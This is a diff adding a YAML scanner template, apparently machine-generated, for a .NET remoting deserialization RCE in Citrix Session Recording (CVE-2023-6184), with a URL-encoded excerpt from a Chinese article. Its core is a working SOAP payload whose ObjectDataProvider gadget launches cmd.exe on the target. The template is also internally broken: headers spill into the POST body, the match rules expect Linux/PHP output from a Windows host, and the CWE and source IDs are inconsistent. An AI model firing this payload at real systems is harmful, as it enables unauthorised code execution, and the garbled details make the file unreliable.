@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-19902'
+Name: '继续Citrix传奇：CVE-2023-5914和CVE-2023-6184'
+CVEId: 'CVE-2023-5914'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/SessionRecordingBroker/RestApiStat.rem'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+    PostData: |-
+      (KHTML, like Gecko) Chrome/117.0.5938.132 Safari/537.36
+      Cache-Control: max-age=0
+      Soapaction: "x"
+      Content-Length: 1673
+      <SOAP-ENV:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"xmlns:xsd="http://www.w3.org/2001/XMLSchema"xmlns:SOAP-ENC="http://schemas.xmlsoap.org/soap/encoding/"xmlns:SOAP-ENV="http://schemas.xmlsoap.org/soap/envelope/"xmlns:clr="http://schemas.microsoft.com/soap/encoding/clr/1.0"SOAP-ENV:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+      <a1:TextFormattingRunProperties id="ref-1"xmlns:a1="http://schemas.microsoft.com/clr/nsassem/Microsoft.VisualStudio.Text.Formatting/Microsoft.PowerShell.Editor%2C%20Version%3D3.0.0.0%2C%20Culture%3Dneutral%2C%20PublicKeyToken%3D31bf3856ad364e35">
+      <ForegroundBrush id="ref-3">&#60;?xml version=&#34;1.0&#34;
+      encoding=&#34;utf-16&#34;?&#62;
+      &#60;ObjectDataProvider MethodName=&#34;Start&#34;
+      IsInitialLoadEnabled=&#34;False&#34;
+      xmlns=&#34;http://schemas.microsoft.com/winfx/2006/xaml/presentation&#34;
+      xmlns:sd=&#34;clr-namespace:System.Diagnostics;assembly=System&#34;
+      xmlns:x=&#34;http://schemas.microsoft.com/winfx/2006/xaml&#34;&#62;
+      &#60;ObjectDataProvider.ObjectInstance&#62;
+      &#60;sd:Process&#62;
+      &#60;sd:Process.StartInfo&#62;
+      &#60;sd:ProcessStartInfo Arguments=&#34;/c cmd.exe /C echo
+      pwned &#38;gt; C:\Users\Public\Downloads\PWNED.txt&#34;
+      StandardErrorEncoding=&#34;{x:Null}&#34;
+      StandardOutputEncoding=&#34;{x:Null}&#34; UserName=&#34;&#34;
+      Password=&#34;{x:Null}&#34; Domain=&#34;&#34;
+      LoadUserProfile=&#34;False&#34; FileName=&#34;cmd&#34; /&#62;
+      &#60;/sd:Process.StartInfo&#62;
+      &#60;/sd:Process&#62;
+      &#60;/ObjectDataProvider.ObjectInstance&#62;
+      &#60;/ObjectDataProvider&#62;</ForegroundBrush>
+      </a1:TextFormattingRunProperties>
+      </SOAP-ENV:Envelope>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】继续Citrix传奇：CVE-2023-5914和CVE-2023-6184
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E继续Citrix传奇：CVE-2023-5914和CVE-2023-6184%3C/h1%3E
+  %3Cp%3E原创 骨哥说事 骨哥说事 2024-03-21 00:00%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3E2023 年底，Assetnote的安全研究团队发现了Citrix两个漏洞，他们与 Citrix 团队合作披露了该信息。%3C/p%3E
+  %3Cp%3ECitrix StoreFront 是一个为用户聚合和呈现来自本地和混合部署的虚拟应用程序和桌面资源的企业应用程序商店，Citrix Session Recording 中的 CVE-2023-6184，它捕获并存储屏幕更新，包括鼠标活动和可视的显示输出。%3C/p%3E
+  %3Cp%3E这两个应用程序都是用 C# 编写的，从源代码分析的角度来看，发现的漏洞很有趣，因为它们都滥用了 C# 生态系统的‘怪癖’。对于 Citrix StoreFront，该团队发现了 CVE-2023-5914，这是一个跨站点脚本问题，无需身份验证即可利用，此漏洞可通过在 SSO 流中的 XML 解析过程中强制显示错误消息来利用。对于 Citrix Session Recording，该团队发现了 CVE-2023-6184，这是一个由不安全的 .NET 远程处理配置导致的 RCE 漏洞，允许不安全的反序列化。%3C/p%3E
+  %3Cp%3E由于在默认配置下安装时，该漏洞似乎需要身份验证，这就是为什么它在 Citrix 中的 CVSS 评分较低，仅为 5.0的原因。%3C/p%3E
+  %3Ch1%3ECVE-2023-5914%3C/h1%3E
+  %3Cp%3E漏洞利用流程图：%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845691698163.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E使用 dnSpy 反编译应用程序后，搜索从 BaseMvcController 继承的所有类，然后，该团队查看每个结果并验证每个结果上的哪些端点无需身份验证即可访问，其中一个端点是 SamlTestController 上的 /Citrix/teststoreAuth/SamlTest ，该方法的代码如下：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E[AcceptVerbs(HttpVerbs.Get | HttpVerbs.Post)]
+  public ActionResult Test()
+  {
+   try
+   {
+   if (base.Request.HttpMethod.Equals(HttpVerbs.Get.
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-52086）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=152086
+  https://github.com/gelusus/wxvl
+  https://github.com/dotnet/runtime/blob/main/src/libraries/System.Private.Xml/src/Resources/Strings.resx），发现
+  https://github.com/pwntester/ysoserial.net）
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745845691698163.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 继续Citrix传奇：CVE-2023-5914和CVE-2023-6184
+    Description: |
+      【语料描述】继续Citrix传奇：CVE-2023-5914和CVE-2023-6184
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E继续Citrix传奇：CVE-2023-5914和CVE-2023-6184%3C/h1%3E
+      %3Cp%3E原创 骨哥说事 骨哥说事 2024-03-21 00:00%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3E2023 年底，Assetnote的安全研究团队发现了Citrix两个漏洞，他们与 Citrix 团队合作披露了该信息。%3C/p%3E
+      %3Cp%3ECitrix StoreFront 是一个为用户聚合和呈现来自本地和混合部署的虚拟应用程序和桌面资源的企业应用程序商店，Citrix Session Recording 中的 CVE-2023-6184，它捕获并存储屏幕更新，包括鼠标活动和可视的显示输出。%3C/p%3E
+      %3Cp%3E这两个应用程序都是用 C# 编写的，从源代码分析的角度来看，发现的漏洞很有趣，因为它们都滥用了 C# 生态系统的‘怪癖’。对于 Citrix StoreFront，该团队发现了 CVE-2023-5914，这是一个跨站点脚本问题，无需身份验证即可利用，此漏洞可通过在 SSO 流中的 XML 解析过程中强制显示错误消息来利用。对于 Citrix Session Recording，该团队发现了 CVE-2023-6184，这是一个由不安全的 .NET 远程处理配置导致的 RCE 漏洞，允许不安全的反序列化。%3C/p%3E
+      %3Cp%3E由于在默认配置下安装时，该漏洞似乎需要身份验证，这就是为什么它在 Citrix 中的 CVSS 评分较低，仅为 5.0的原因。%3C/p%3E
+      %3Ch1%3ECVE-2023-5914%3C/h1%3E
+      %3Cp%3E漏洞利用流程图：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845691698163.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E使用 dnSpy 反编译应用程序后，搜索从 BaseMvcController 继承的所有类，然后，该团队查看每个结果并验证每个结果上的哪些端点无需身份验证即可访问，其中一个端点是 SamlTestController 上的 /Citrix/teststoreAuth/SamlTest ，该方法的代码如下：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E[AcceptVerbs(HttpVerbs.Get | HttpVerbs.Post)]
+      public ActionResult Test()
+      {
+       try
+       {
+       if (base.Request.HttpMethod.Equals(HttpVerbs.Get.
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-52086）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-52086)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-52086). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
